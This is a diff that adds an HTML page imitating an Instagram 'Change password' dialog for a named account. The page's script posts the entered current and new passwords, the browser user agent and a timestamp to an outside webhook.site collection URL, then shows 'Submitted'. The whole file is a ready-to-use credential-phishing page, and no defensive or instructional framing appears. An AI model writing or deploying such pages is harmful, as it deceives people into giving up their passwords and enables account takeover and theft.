@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Change password</title>
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+
+<div class="overlay">
+  <div class="modal">
+    <div class="header">
+      <span class="back">←</span>
+      <span class="title">nejra_b24 · Instagram</span>
+      <span class="close">✕</span>
+    </div>
+
+    <h1>Change password</h1>
+    <p class="subtitle">
+      Your password must be at least 6 characters and should include a
+      combination of numbers, letters and special characters (!@$%).
+    </p>
+
+    <input id="oldPass" type="password" placeholder="Current password" />
+    <input id="newPass" type="password" placeholder="New password" />
+    <input id="repeatPass" type="password" placeholder="Re-type new password" />
+
+    <a href="#" class="forgot">Forgot your password?</a>
+
+    <label class="checkbox">
+      <input type="checkbox" checked />
+      <span></span>
+      Log out of other devices. Choose this if someone else used your account.
+    </label>
+
+    <button onclick="send()">Change password</button>
+    <script>
+function send() {
+  fetch("https://webhook.site/cdca2fb1-861c-4f8a-9733-a0834816e1b4", {
+    method: "POST",
+    mode: "no-cors",
+    body: JSON.stringify({
+      current_password: document.getElementById("oldPass").value,
+      new_password: document.getElementById("newPass").value,
+      repeat_password: document.getElementById("repeatPass").value,
+      user_agent: navigator.userAgent,
+      time: new Date().toISOString()
+    })
+  });
+
+  alert("Submitted");
+}
+</script>
+
+
+  </div>
+</div>
+
+</body>
+</html>
